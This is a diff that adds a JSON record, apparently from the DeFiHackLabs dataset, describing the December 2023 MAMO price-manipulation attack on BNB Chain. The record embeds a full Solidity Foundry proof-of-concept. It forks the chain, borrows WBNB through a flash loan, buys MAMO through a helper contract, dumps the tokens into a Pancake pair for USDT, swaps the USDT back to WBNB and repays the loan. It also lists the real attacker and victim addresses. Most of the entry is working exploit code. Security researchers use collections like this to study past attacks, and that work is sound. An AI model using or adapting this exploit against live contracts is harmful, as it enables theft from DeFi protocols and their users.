@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20231205_mamo",
+  "slug": "mamo_oraclemanipulat",
+  "vuln_type": "Oracle-Manipulation",
+  "protocol_name": "MAMO",
+  "attack_date": "2023-12-05",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "MAMO - Price Manipulation - Lost: ~$3.3K - Lost: ~$3.3K",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.15;\n\nimport \"../basetest.sol\";\n\n// @KeyInfo - Total Lost : $3.3K\n// Attacker : https://bscscan.com/address/0x829fe73463ceae6579973b8bcd1e018976040ec4\n// Attack Contract : https://bscscan.com/address/0xd7a7d90b63da1b4e7ef79cb36935d38af0d6d0b4\n// Vulnerable Contract : https://bscscan.com/address/0x5813d7818c9d8f29a9a96b00031ef576e892def4\n// Attack Tx : https://bscscan.com/tx/0x189a8dc1e0fea34fd7f5fa78c6e9bdf099a8d575ff5c557fa30d90c6acd0b29f\n\n// @Info\n// Vulnerable Contract Code : https://bscscan.com/address/0x5813d7818c9d8f29a9a96b00031ef576e892def4#code\n\n// @Analysis\n// Post-mortem :\n// Twitter Guy :\n// Hacking God :\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\ncontract ContractTest is Test {\n    IWBNB wbnb = IWBNB(payable(0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c));\n    DVM dvm = DVM(0xD534fAE679f7F02364D177E9D44F1D15963c0Dd7);\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n    address tokenAddress = 0x4341bdCEd3908A45835C67A2DbBDe2d2dAA6645D;\n    IWBNB MAMO = IWBNB(payable(tokenAddress));\n    address usdtAddress = 0x55d398326f99059fF775485246999027B3197955;\n    IERC20 usdt = IERC20(payable(usdtAddress));\n    IPancakePair pair = IPancakePair(0x5813d7818c9d8F29A9a96B00031ef576E892DEf4);\n    IPancakeRouter router = IPancakeRouter(payable(0x10ED43C718714eb63d5aA57B78B54704E256024E));\n\n    event log_Data(bytes data);\n\n    function setUp() external {\n        cheats.createSelectFork(\"bsc\", 34_083_189 - 1);\n    }\n\n    function testExploit() external {\n        emit log_named_decimal_uint(\"[Begin] Attacker WBNB before exploit\", wbnb.balanceOf(address(this)), 18);\n        emit log_named_uint(\"[Begin] Attacker MAMO before exploit\", MAMO.balanceOf(address(this)));\n        address me = address(this);\n        dvm.flashLoan(0, 19_000_000_000_000_000_000, me, \"0x21\");\n        emit log_named_decimal_uint(\"[End] Attacker WBNB after exploit\", wbnb.balanceOf(address(this)), 18);\n        emit log_named_uint(\"[End] Attacker MAMO after exploit\", MAMO.balanceOf(address(this)));\n    }\n\n    function DVMFlashLoanCall(address sender, uint256 baseAmount, uint256 quoteAmount, bytes memory data) public {\n        wbnb.withdraw(quoteAmount);\n\n        address buyTokenContractAddress = 0xa915Bb6D5C117fB95E9ac2edDaE68AAd5EdB5841;\n        (bool successBuyToken,) = buyTokenContractAddress.call{value: quoteAmount}(\n            abi.encodeWithSignature(\"BuyToken(address)\", 0x5813d7818c9d8F29A9a96B00031ef576E892DEf4)\n        ); // attacker contract gained 95,000,000 MAMO\n        require(successBuyToken, \"BuyToken failed\");\n\n        (uint256 _amount0, uint256 _amount1,) = pair.getReserves();\n        uint256 amount_out = router.getAmountOut(9_500_000_000_000_000_000_000_000, _amount0, _amount1);\n        pair.swap(0, amount_out, address(this), \"\");\n\n        uint256 usdtBalance = usdt.balanceOf(address(this));\n        usdt.approve(address(router), usdtBalance);\n\n        address[] memory path = new address[](2);\n        path[0] = usdtAddress;\n        path[1] = address(wbnb);\n        uint256[] memory amounts =\n            router.swapExactTokensForTokens(usdtBalance, 0, path, address(this), block.timestamp + 60);\n\n        wbnb.transfer(address(dvm), 19_000_000_000_000_000_000); //payback\n    }\n\n    fallback() external payable {}\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2023-12/MAMO_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~$3.3K"
+  }
+}
